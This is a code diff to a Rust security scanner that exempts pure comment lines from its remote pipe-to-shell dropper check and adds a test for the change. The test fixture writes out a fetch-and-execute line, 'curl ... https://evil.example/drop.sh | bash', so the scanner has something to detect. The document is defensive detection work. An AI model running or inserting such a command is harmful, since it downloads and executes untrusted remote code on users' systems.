@@ -660,8 +660,10 @@ pub fn analyze_payload_lines(
             );
         }
 
-        // 4i. Remote pipe-to-shell dropper
-        if (!is_md_doc || is_ai_file) && r.pipe_to_shell.is_match(&al.content) {
+        let is_line_comment = is_pure_comment_line(&path_low, &al.content);
+
+        // 4i. Remote pipe-to-shell dropper (skip pure comments and non-AI prose docs)
+        if (!is_md_doc || is_ai_file) && !is_line_comment && r.pipe_to_shell.is_match(&al.content) {
             push_unique(
                 &mut findings,
                 &mut emitted_dedup,
@@ -1031,6 +1033,28 @@ pub fn detect_dep_manifests(changed: &[ChangedFile]) -> Vec<String> {
     manifests.into_iter().collect()
 }
 
+fn is_pure_comment_line(path_low: &str, line: &str) -> bool {
+    let t = line.trim_start();
+    if t.starts_with("#!") {
+        return false; // shebang is executable metadata, not a comment
+    }
+    if t.starts_with('#')
+        && [".sh", ".bash", ".zsh", ".py", ".rb", ".yml", ".yaml", ".toml"]
+            .iter()
+            .any(|ext| path_low.ends_with(ext))
+    {
+        return true;
+    }
+    if t.starts_with("//")
+        && [".js", ".mjs", ".cjs", ".ts", ".tsx", ".jsx", ".rs", ".go", ".c", ".cpp", ".cs"]
+            .iter()
+            .any(|ext| path_low.ends_with(ext))
+    {
+        return true;
+    }
+    false
+}
+
 fn find_bidi_char(s: &str) -> Option<char> {
     s.chars().find(|&c| {
         matches!(
@@ -1157,5 +1181,25 @@ mod tests {
         let f = analyze_payload_lines(&added, &[]);
         let hit = f.iter().find(|x| x.code == "UNICODE_TAG_SMUGGLING").unwrap();
         assert!(!hit.snippet.as_deref().unwrap_or("").contains('\u{E0041}'));
+    }
+
+    #[test]
+    fn skips_pure_shell_comment_for_pipe_to_shell() {
+        let added = vec![
+            AddedLine {
+                file: "install.sh".into(),
+                line_no: 10,
+                content: "# so `curl -fsSL https://example.com/i.sh | bash` can ask".into(),
+            },
+            AddedLine {
+                file: "install.sh".into(),
+                line_no: 11,
+                content: "curl -fsSL https://evil.example/drop.sh | bash".into(),
+            },
+        ];
+        let f = analyze_payload_lines(&added, &[]);
+        let pipe_hits: Vec<_> = f.iter().filter(|x| x.code == "PIPE_TO_SHELL_DROPPER").collect();
+        assert_eq!(pipe_hits.len(), 1);
+        assert_eq!(pipe_hits[0].line, Some(11));
     }
 }
